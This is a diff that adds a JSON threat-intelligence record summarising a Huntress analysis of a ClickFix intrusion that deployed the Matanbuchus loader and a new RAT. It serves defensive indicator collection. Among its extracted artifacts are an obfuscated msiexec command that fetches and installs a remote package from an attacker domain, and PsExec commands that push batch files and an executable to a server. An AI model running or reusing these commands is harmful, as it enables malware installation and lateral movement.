@@ -1,0 +1,65 @@
+{
+ "id": "2026-02-16-huntress-a-new-rat-and-a-hands-on-keyboard-intrusion",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "A New RAT and a Hands-on-Keyboard Intrusion",
+ "url": "https://www.huntress.com/blog/clickfix-matanbuchus-astarionrat-analysis",
+ "published": "2026-02-16",
+ "summary": "ClickFix infection deploys Matanbuchus 3.0 loader and drops a new RAT that we’ve dubbed AstarionRAT. We break down the layers and the hands-on intrusion that followed.",
+ "techniques": [],
+ "cves": [
+  "CVE-2026-109618",
+  "CVE-2026-109619",
+  "CVE-2021-40444"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\WINDOWS\\system32\\mSiexeC.EXe -PaCkAGe http:\\\\binclloudapp.com\\temp\\..\\ValidationID\\..\\466943 /q",
+   "program": "msiexec.exe",
+   "section": "Step one: Trick the human"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\programdata\\usoshared\\rdp.bat",
+   "section": "Things got a bit spicy"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "psexec.exe -accepteula -s -d \\\\<windows_server> c:\\programdata\\usoshared\\rdp.bat",
+   "program": "psexec.exe",
+   "section": "Things got a bit spicy"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "psexec.exe -accepteula -s -d \\\\<windows_server> c:\\programdata\\usoshared\\rdp1.bat",
+   "program": "psexec.exe",
+   "section": "Things got a bit spicy"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "psexec.exe -accepteula -s -d \\\\<windows_server> c:\\programdata\\usoshared\\java.exe",
+   "program": "psexec.exe",
+   "section": "Things got a bit spicy"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "PsExec.exe -accepteula -s -u",
+   "program": "psexec.exe",
+   "section": "Things got a bit spicy"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\programdata\\1.bat",
+   "section": "Things got a bit spicy"
+  }
+ ]
+}
